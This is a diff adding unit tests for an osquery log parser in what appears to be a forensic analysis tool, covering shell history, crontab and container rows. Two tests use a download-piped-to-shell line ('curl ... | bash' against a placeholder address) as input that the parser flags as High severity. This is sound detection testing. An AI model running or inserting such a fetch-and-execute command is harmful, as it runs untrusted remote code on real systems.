@@ -232,6 +232,87 @@ describe("parseOsqueryLog — long values that differ only near the end (#4216)"
   });
 });
 
+// #4221: the shell history, crontab and container tables keep the command in a column named `command`.
+describe("parseOsqueryLog — tables that name the column `command` (#4221)", () => {
+  const rows = (name: string, ...columns: object[]) =>
+    parseOsqueryLog(ndjson(...columns.map((c) => line({ name, columns: c }))));
+  const stored = (events: SiemEvent[]): ForensicEvent[] =>
+    events.map((e, i) => ({
+      ...e,
+      id: `o1e${i + 1}`,
+      mitreTechniques: e.mitreTechniques ?? [],
+      relatedFindingIds: [],
+      sourceScreenshots: [],
+    }));
+  const history = (command: string) => ({
+    uid: "1000",
+    time: "0",
+    command,
+    history_file: "/root/.bash_history",
+  });
+  const tables: [string, (command: string) => object][] = [
+    ["shell_history", history],
+    [
+      "crontab",
+      (command) => ({ event: "", minute: "5", hour: "*", month: "*", command, path: "/etc/cron.d/example" }),
+    ],
+    [
+      "docker_containers",
+      (command) => ({ id: "0123456789ab", name: "/app1", image: "example/app:1", command, state: "running" }),
+    ],
+  ];
+  const processes = (r: { iocs: { type: string; value: string }[] }) =>
+    r.iocs.filter((i) => i.type === "process").map((i) => i.value);
+
+  it.each(tables)("gives two commands of %s two rows, each with its command", (name, columns) => {
+    const commands = ["/opt/example/report.sh --daily", "/opt/example/sync.sh --all"];
+    const { events } = rows(name, ...commands.map(columns));
+    expect(events).toHaveLength(2);
+    for (const c of commands)
+      expect(events.filter((e) => e.description.includes(`command=${c}`))).toHaveLength(1);
+    expect(correlateEvents(stored(events))).toHaveLength(2);
+  });
+
+  it.each(tables)("grades a download piped to a shell in %s High", (name, columns) => {
+    const r = rows(name, columns("curl http://203.0.113.10/x.sh | bash"));
+    expect(r.events).toMatchObject([{ severity: "High" }]);
+    expect(r.events[0].mitreTechniques).toContain("T1059.004");
+    expect(r.iocs.map((i) => i.value)).toContain("http://203.0.113.10/x.sh");
+  });
+
+  it("takes no process name from a typed line, and keeps the path of a crontab row", () => {
+    const setting = ["PGPASS", "WORD=", "Example-Pass1"].join("");
+    for (const command of [`${setting} psql -h db`, "cd /srv"]) {
+      const r = rows("shell_history", history(command));
+      expect(r.events[0]).not.toHaveProperty("processName");
+      expect(processes(r)).toEqual([]);
+    }
+    const [, crontab] = tables[1];
+    expect(rows("crontab", crontab("cd /srv")).events[0].path).toBe("/etc/cron.d/example");
+  });
+
+  it("ignores process ids when it counts, and not addresses", () => {
+    const kill = ["44101", "55202"].map((pid) => history(`kill -9 ${pid}`));
+    expect(rows("shell_history", ...kill).events).toMatchObject([{ count: 2 }]);
+    const ping = ["192.0.2.10", "192.0.2.11"].map((ip) => history(`ping ${ip}`));
+    expect(rows("shell_history", ...ping).events).toHaveLength(2);
+  });
+
+  it("grades the process command line when a row has both columns", () => {
+    const both = { ...history("curl http://203.0.113.10/x.sh | bash"), cmdline: "ls /srv" };
+    const r = rows("example", both);
+    expect(r.events[0].severity).toBe("Info");
+    expect(processes(r)).toEqual(["ls"]);
+  });
+
+  it("shows the start of a long command and a mark, and keeps the full command on the row", () => {
+    const command = `/opt/example/run.sh ${"--option=value ".repeat(12)}--last`;
+    const [e] = rows("shell_history", history(command)).events;
+    expect(e.description).toMatch(/command=.{120}#[0-9a-f]{16}, uid=1000/);
+    expect(e.commandLine).toBe(command);
+  });
+});
+
 describe("detectImportKind — routes osquery result logs", () => {
   it("detects an osquery differential line as osquery", () => {
     expect(detectImportKind("osqueryd.results.log", ndjson(line({})))).toBe("osquery");
